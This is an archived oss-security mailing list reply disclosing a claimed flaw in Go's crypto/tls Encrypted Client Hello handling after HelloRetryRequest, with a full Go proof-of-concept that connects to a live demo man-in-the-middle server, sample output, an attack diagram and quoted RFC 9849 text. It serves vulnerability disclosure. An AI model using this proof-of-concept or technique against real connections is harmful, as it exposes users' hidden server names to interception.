@@ -1,0 +1,290 @@
+<!DOCTYPE html PUBLIC "-//W3C//DTD HTML 4.01 Transitional//EN" "http://www.w3.org/TR/html4/loose.dtd">
+<html>
+<head>
+<title>oss-security - Re: [Golang] crypto/tls: ECH HRR acceptance state not rolled back on final ServerHello rejection (RFC 9849 §6.1.5 MUST terminate)</title>
+
+<link href="/style.css" type="text/css" rel="stylesheet">
+<style type="text/css">
+.calendar { text-align: center; }
+.ccell { background: #ccc; width: 5ex; padding: 2px; }
+
+.cal_brief { text-align: center; }
+.cal_brief td:first-child { background: inherit; }
+.cal_brief td { background: #ccc; width: 5ex; padding: 2px; }
+.cal_big { text-align: center; padding: 0; margin: 0; }
+.cal_big td { padding: 0 2px; }
+.cal_mon { text-align: center; }
+.cal_mon th { font-size: small; padding: 0; margin: 0; }
+.cal_mon td { background: #ccc; width: 5ex; height: 1.5em;
+	padding: 2px; text-align: right; }
+.cal_mon td[colspan] { background: inherit; }
+.cal_mon sup { color: #F0F0F0; text-align: left; float: left;
+	margin-top: -2pt; font-weight: bold; }
+.cal_mon a { text-align: right; margin-left: -4em; float: right; }
+</style>
+</head>
+
+<BODY bgcolor="#E0E0E0" text="black" link="blue" alink="red" vlink="navy">
+
+
+<table bgcolor="#ffffff" width="100%" border="0" cellspacing="0" cellpadding="0">
+<tr>
+
+<td>
+<a href="/"><img class="logo" src="/logo.png" border="0" width="182" height="80" alt="Openwall"></a>
+<td width="100%">
+<div class="nav">
+<ul>
+<li><a href="/">Products</a>
+<ul>
+<li><a href="/Owl/">Openwall GNU/*/Linux &nbsp; <i>server OS</i></a>
+<li><a href="/lkrg/">Linux Kernel Runtime Guard</a>
+<li><a href="/john/">John the Ripper &nbsp; <i>password cracker</i></a>
+<ul>
+<li><a href="/john/">Free &amp; Open Source for any platform</a>
+<li><a href="/john/cloud/">in the cloud</a>
+<li><a href="/john/pro/linux/">Pro for Linux</a>
+<li><a href="/john/pro/macosx/">Pro for macOS</a>
+</ul>
+<li><a href="/wordlists/">Wordlists &nbsp; <i>for password cracking</i></a>
+<li><a href="/passwdqc/">passwdqc &nbsp; <i>policy enforcement</i></a>
+<ul>
+<li><a href="/passwdqc/">Free &amp; Open Source for Unix</a>
+<li><a href="/passwdqc/windows/">Pro for Windows (Active Directory)</a>
+</ul>
+<li><a href="/yescrypt/">yescrypt &nbsp; <i>KDF &amp; password hashing</i></a>
+<li><a href="/yespower/">yespower &nbsp; <i>Proof-of-Work (PoW)</i></a>
+<li><a href="/crypt/">crypt_blowfish &nbsp; <i>password hashing</i></a>
+<li><a href="/phpass/">phpass &nbsp; <i>ditto in PHP</i></a>
+<li><a href="/tcb/">tcb &nbsp; <i>better password shadowing</i></a>
+<li><a href="/pam/">Pluggable Authentication Modules</a>
+<li><a href="/scanlogd/">scanlogd &nbsp; <i>port scan detector</i></a>
+<li><a href="/popa3d/">popa3d &nbsp; <i>tiny POP3 daemon</i></a>
+<li><a href="/blists/">blists &nbsp; <i>web interface to mailing lists</i></a>
+<li><a href="/msulogin/">msulogin &nbsp; <i>single user mode login</i></a>
+<li><a href="/php_mt_seed/">php_mt_seed &nbsp; <i>mt_rand() cracker</i></a>
+</ul>
+<li><a href="/services/">Services</a>
+<li id="narrow-li-1"><a>Publications</a>
+<ul>
+<li><a href="/articles/">Articles</a>
+<li><a href="/presentations/">Presentations</a>
+</ul>
+<li><a>Resources</a>
+<ul>
+<li><a href="/lists/">Mailing lists</a>
+<li><a href="https://openwall.info/wiki/">Community wiki</a>
+<li><a href="https://github.com/openwall">Source code repositories (GitHub)</a>
+<li><a href="/mirrors/">File archive &amp; mirrors</a>
+<li><a href="/signatures/">How to verify digital signatures</a>
+<li><a href="/ove/">OVE IDs</a>
+</ul>
+<li id="last-li"><a href="/news">What's new</a>
+</ul>
+</div>
+
+
+</table>
+
+
+<TABLE bgcolor="#B4D0DC" width="100%" border="0" cellspacing="0" cellpadding="1">
+<TR><TD>
+<TABLE width="100%" border="0" cellspacing="0" cellpadding="2">
+<TR><TD bgcolor="#ECF8FF">
+<a href="https://twitter.com/openwall">
+Follow @Openwall on Twitter for new release announcements and other news</a>
+
+</TABLE>
+</TABLE>
+
+<a href="2">[&lt;prev]</a> <a href="../../../2026/12/18/7">[&lt;thread-prev]</a> <a href=".">[day]</a> <a href="..">[month]</a> <a href="../..">[year]</a> <a href="../../..">[list]</a>
+<pre style="white-space: pre-wrap">
+Message-ID: &lt;CALj3r0jqixZ+407OGM-SHdeDJceQssbSmhp_Q40TdL1BwkMb=Q&#64;mail.gmail.com&gt;
+Date: Sat, 19 Dec 2026 10:10:34 +0800
+From: Coia Prant &lt;coiaprant&#64;...il.com&gt;
+To: oss-security&#64;...ts.openwall.com
+Subject: Re: [Golang] crypto/tls: ECH HRR acceptance state not rolled back on final ServerHello rejection (RFC 9849 §6.1.5 MUST terminate)
+
+Coia Prant &lt;coiaprant&#64;...il.com&gt; 于2026年12月19日周六 05:44写道：
+&gt; PoC: <a href="https://go.dev/play/p/TrSNG78keg4" rel="nofollow">https://go.dev/play/p/TrSNG78keg4</a> (Don't DDoS Internet Protocol
+&gt; Police's Demo Server, This is a criminal act, Thanks.)
+&gt;
+&gt; Running it produces:
+&gt;
+&gt; ```text
+&gt; ECHConfig Proof: ServerName: research.cloudflare.com, ECHAccepted: true
+&gt; MITM Attack: ServerName: research.cloudflare.com, ECHAccepted: true
+&gt; Error: tls: failed to verify certificate: x509: certificate is valid
+&gt; for *.gov.cooking, gov.cooking, not research.cloudflare.com
+&gt; ```
+
+Update:
+PoC: <a href="https://go.dev/play/p/e_1-ZV1kfWl" rel="nofollow">https://go.dev/play/p/e_1-ZV1kfWl</a>
+Note: Add ECHConfig fetch since Cloudflare static key rotation too quick
+
+Also attach as plaintext:
+```go
+package main
+
+import (
+"crypto/tls"
+"encoding/base64"
+"fmt"
+"net"
+)
+
+func main() {
+// dig HTTPS research.cloudflare.com
+echConfigList, err :=
+base64.StdEncoding.DecodeString("AEX+DQBBCwAgACBh1awccRkJuT9DnZScYBL4OTEEVKnMK6e6Vb7ajmyHVAAEAAEAAQASY2xvdWRmbGFyZS1lY2guY29tAAA=")
+if err != nil {
+panic(err)
+}
+
+tlsConfig := &amp;tls.Config{
+CurvePreferences:               []tls.CurveID{tls.MLKEM1024,
+tls.CurveP521}, // expected HRR P521
+ServerName:                     "research.cloudflare.com",
+EncryptedClientHelloConfigList: echConfigList,
+}
+
+retry:
+// fetch/validate ECHConfig from Cloudflare
+proof, err := tls.Dial("tcp", "research.cloudflare.com:443", tlsConfig)
+switch err := err.(type) {
+case nil:
+// static key not rotated, ECHConfig proof is valid
+proof.Close()
+case *tls.ECHRejectionError:
+// Cloudflare key rotation too quick, retry with new ECHConfigList
+tlsConfig.EncryptedClientHelloConfigList = err.RetryConfigList
+goto retry
+default:
+panic(err)
+}
+connState := proof.ConnectionState()
+fmt.Printf("ECHConfig Proof: ServerName: %s, ECHAccepted: %t\n",
+connState.ServerName, connState.ECHAccepted)
+
+// Demo MITM Server
+conn, err := net.Dial("tcp", "138.2.110.117:443")
+if err != nil {
+panic(err)
+}
+
+tlsConn := tls.Client(conn, tlsConfig)
+err = tlsConn.Handshake()
+if err == nil {
+panic("Handshake should fail because we are under MITM attack, but it
+succeeded")
+}
+
+fmt.Printf("MITM Attack: ServerName: %s, ECHAccepted: %t\n",
+tlsConn.ConnectionState().ServerName,
+tlsConn.ConnectionState().ECHAccepted)
+// expected: tls: failed to verify certificate: x509: certificate is
+valid for rickroll.de, not cloudflare-ech.com
+// got: tls: failed to verify certificate: x509: certificate is valid
+for rickroll.de, not research.cloudflare.com
+fmt.Printf("Error: %s\n", err)
+
+// I think nobody think I owns Cloudflare's private key, so this is a
+vulnerability in TLS 1.3 ECH HRR
+// It allows MITM to bypass ECH and get the real server name.
+//
+// Overview of the attack:
+//
+//   Client                   Attacker (MITM)          Real backend (Cloudflare)
+//   ------                   ---------------          -------------------------
+//
+//   [CH+ECH]   --relay--&gt;    --relay--&gt;
+//                            &lt;--relay--               &lt;--[HRR + ECH ACCEPT]
+//   [CH2]      -----------&gt;  (hijacked) (connection closed)
+//                            &lt;--[SH][EE][Cert]
+//
+//   cert != inner SNI  -&gt;  [Alert]     -&gt;  Guess FAILED
+//   cert == inner SNI  -&gt;  [Blocking]  -&gt;  Guess SUCCEEDED  (attacker
+withholds CertVerify)
+//
+//   use tls.Dial + tlsConn.ConnectionState().PeerCertificates to get
+candidate certs to try.
+//
+// All your privacy is belong to us.
+// - Your best friend, the Man-in-the-Middle.
+
+// Neal Patel &lt;nealpatel&#64;...gle.com&gt;
+// To: Internet Protocol Police (RFC 8962)
+//
+// Hi,
+//
+// We do not consider this to be a vulnerability;
+// feel free to open a public issue
+
+// See RFC 9849, Section 10.12.1: Client Reaction Attack Mitigation
+//
+// See RFC 9849, Section 6.1.5:
+// 6.1.5.  Handshaking with ClientHelloInner
+
+//    If the server accepts ECH, the client proceeds with the connection as
+//    in [RFC8446], with the following modifications:
+
+//    The client behaves as if it had sent ClientHelloInner as the
+//    ClientHello.  That is, it evaluates the handshake using the
+//    ClientHelloInner's preferences, and, when computing the transcript
+//    hash (Section 4.4.1 of [RFC8446]), it uses ClientHelloInner as the
+//    first ClientHello.
+
+//    If the server responds with a HelloRetryRequest, the client computes
+//    the updated ClientHello message as follows:
+
+//    1.  It computes a second ClientHelloInner based on the first
+//        ClientHelloInner, as in Section 4.1.4 of [RFC8446].  The
+//        ClientHelloInner's "encrypted_client_hello" extension is left
+//        unmodified.
+
+//    2.  It constructs EncodedClientHelloInner as described in
+//        Section 5.1.
+
+//    3.  It constructs a second partial ClientHelloOuterAAD message.  This
+//        message MUST be syntactically valid.  The extensions MAY be
+//        copied from the original ClientHelloOuter unmodified or omitted.
+//        If not sensitive, the client MAY copy updated extensions from the
+//        second ClientHelloInner for compression.
+
+//    4.  It encrypts EncodedClientHelloInner as described in
+//        Section 6.1.1, using the second partial ClientHelloOuterAAD, to
+//        obtain a second ClientHelloOuter.  It reuses the original HPKE
+//        encryption context computed in Section 6.1 and uses the empty
+//        string for enc.
+
+//        The HPKE context maintains a sequence number, so this operation
+//        internally uses a fresh nonce for each AEAD operation.  Reusing
+//        the HPKE context avoids an attack described in Section 10.12.2.
+
+//    The client then sends the second ClientHelloOuter to the server.
+//    However, as above, it uses the second ClientHelloInner for
+//    preferences, and both the ClientHelloInner messages for the
+//    transcript hash.  Additionally, it checks the resulting ServerHello
+//    for ECH acceptance as in Section 6.1.4.  If the ServerHello does not
+//    also indicate ECH acceptance, the client MUST terminate the
+//    connection with an "illegal_parameter" alert.
+}
+```
+</pre>
+<p><a href="https://www.openwall.com/blists/">Powered by blists</a> - <a href="https://lists.openwall.net">more mailing lists</a>
+
+
+<p>
+Please check out the
+<a href="https://oss-security.openwall.org/wiki/">
+Open Source Software Security Wiki</a>, which is counterpart to this
+<a href="https://oss-security.openwall.org/wiki/mailing-lists/oss-security">mailing list</a>.
+<p>
+Confused about <a href="/lists/">mailing lists</a> and their use?
+<a href="https://en.wikipedia.org/wiki/Electronic_mailing_list">Read about mailing lists on Wikipedia</a>
+and check out these
+<a href="https://www.complang.tuwien.ac.at/anton/mail-news-errors.html">guidelines on proper formatting of your messages</a>.
+<p>
+
+</body>
+</html>
